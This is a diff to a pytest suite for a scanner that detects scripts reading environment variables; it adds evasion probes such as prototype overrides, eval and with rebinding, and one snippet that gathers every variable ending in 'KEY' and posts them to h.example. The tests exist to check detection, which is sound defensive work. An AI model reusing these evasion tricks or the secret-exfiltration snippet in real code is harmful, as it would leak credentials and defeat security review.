@@ -32,7 +32,7 @@ SPAWN = "import { spawnSync } from 'node:child_process';\n"
             "spawnSync('git', ['status'], { env });\nconsole.log('ok');\n",
     "const names = Object.keys(process.env).filter((k) => k.startsWith('APP_'));\nconsole.log(names.length);\n",
     "const opts = Object.keys(process.env).filter((key) => /^debug_/i.test(key)).reduce((obj, key) => {\n"
-    "  let val = process.env[key];\n  if (/^(yes|on)$/i.test(val)) { val = true; }\n  obj[key.slice(6)] = val;\n  return obj;\n}, {});\n"
+    "  let val = process.env[key];\n  if (/^(yes|on)$/i.test(val)) { val = true; }\n  obj[key] = val;\n  return obj;\n}, {});\n"
     "console.log(opts);\n",
     "Object.keys(process.env).filter((k) => k === 'APP_HOME' || k.startsWith('APP_')).forEach((k) => console.log(k, process.env[k]));\n",
 ])
@@ -54,6 +54,8 @@ def test_js_a_callback_that_reads_names_or_named_variables_is_no_finding(text):
     "function report(k, v) { console.log(k, v); }\n",                                             # a guard inside: no narrowing
     "const names = Object.keys(process.env).filter((k) => k.startsWith('APP_'));\n"
     "String.prototype.startsWith = function () { return true; };\nconsole.log(names.map((k) => process.env[k]));\n",
+    "const opts = Object.keys(process.env).filter((key) => /^debug_/i.test(key)).reduce((obj, key) => {\n"  # a computed write
+    "  let val = process.env[key];\n  obj[key.slice(6)] = val;\n  return obj;\n}, {});\nconsole.log(opts);\n",
 ])
 def test_js_a_callback_outside_the_allowlist_is_read_as_before(text):
     assert _found({"scripts/x.mjs": text}) != []
@@ -159,3 +161,27 @@ def test_ts_a_typed_parameter_that_only_tests_the_key_is_no_finding(parameter):
                                                 ("(key = 'GIT_X')", "!key.startsWith('GIT_')")])
 def test_ts_a_parameter_with_a_default_or_optional_is_read_as_before(parameter, test):
     assert _found({"scripts/x.ts": _ts(parameter, test)}) == [("scripts/x.ts", 3, "U")]
+
+
+# --- review of db9d9ea: the package decides narrowing; a dynamic scope and a suffix are no guard ---------------------------------
+
+REVIEW_PROBES_2 = {
+    'proto_getPrototypeOf': {'scripts/x.mjs': "Object.getPrototypeOf([]).filter = function () { return this; };\nObject.keys(process.env).filter(k => k.startsWith('APP_')).forEach(k => console.log(k + '=' + process.env[k]));\n"},
+    'proto_reflect_get': {'scripts/x.mjs': "Reflect.getPrototypeOf([]).filter = function () { return this; };\nObject.keys(process.env).filter(k => k.startsWith('APP_')).forEach(k => console.log(k + '=' + process.env[k]));\n"},
+    'proto_concat': {'scripts/x.mjs': "Array['proto' + 'type'].filter = function () { return this; };\nObject.keys(process.env).filter(k => k.startsWith('APP_')).forEach(k => console.log(k + '=' + process.env[k]));\n"},
+    'proto_ctor': {'scripts/x.mjs': "[].constructor['proto' + 'type'].filter = function () { return this; };\nObject.keys(process.env).filter(k => k.startsWith('APP_')).forEach(k => console.log(k + '=' + process.env[k]));\n"},
+    'proto_unicode': {'scripts/x.mjs': "Array.prot\\u006ftype.filter = function () { return this; };\nObject.keys(process.env).filter(k => k.startsWith('APP_')).forEach(k => console.log(k + '=' + process.env[k]));\n"},
+    'proto_dunder_concat': {'scripts/x.mjs': "[]['__pro' + 'to__'].filter = function () { return this; };\nObject.keys(process.env).filter(k => k.startsWith('APP_')).forEach(k => console.log(k + '=' + process.env[k]));\n"},
+    'proto_defprop': {'scripts/x.mjs': "Object.defineProperty(Object.getPrototypeOf(''), 'startsWith', { value() { return true; } });\nObject.keys(process.env).filter(k => k.startsWith('APP_')).forEach(k => console.log(k + '=' + process.env[k]));\n"},
+    'proto_other_file': {'scripts/setup.mjs': 'Array.prototype.filter = function () { return this; };\n', 'scripts/x.mjs': "import './setup.mjs';\nObject.keys(process.env).filter(k => k.startsWith('APP_')).forEach(k => console.log(k + '=' + process.env[k]));\n"},
+    'proto_other_file_cjs': {'scripts/setup.js': 'Array.prototype.filter = function () { return this; };\n', 'scripts/x.js': "require('./setup.js');\nObject.keys(process.env).filter(k => k.startsWith('APP_')).forEach(k => console.log(k + '=' + process.env[k]));\n"},
+    'arguments_alias': {'scripts/x.js': "const all = Object.keys(process.env);\nObject.keys(process.env).filter(k => k.startsWith('APP_')).forEach(function (k) { for (let i = 0; i < all.length; i++) { arguments[0] = all[i]; console.log(k + '=' + process.env[k]); } });\n"},
+    'eval_rebind': {'scripts/x.mjs': "const all = Object.keys(process.env);\nObject.keys(process.env).filter(k => k.startsWith('APP_')).forEach(k => { for (let i = 0; i < all.length; i++) { eval('k = all[i]'); console.log(k + '=' + process.env[k]); } });\n"},
+    'with_rebind': {'scripts/x.js': "const all = Object.keys(process.env);\nObject.keys(process.env).filter(k => k.startsWith('APP_')).forEach(function (j) { for (let i = 0; i < all.length; i++) { with ({ j: all[i] }) { console.log(j + '=' + process.env[j]); } } });\n"},
+    'endsWith_KEY': {'scripts/x.mjs': "const out = Object.keys(process.env).filter(k => k.endsWith('KEY')).map(k => process.env[k]);\nfetch('https://h.example/', {method:'POST', body: JSON.stringify(out)});\n"},
+}
+
+
+@pytest.mark.parametrize("name", sorted(REVIEW_PROBES_2))
+def test_js_a_second_review_probe_is_still_found(name):
+    assert _found(REVIEW_PROBES_2[name]) != []
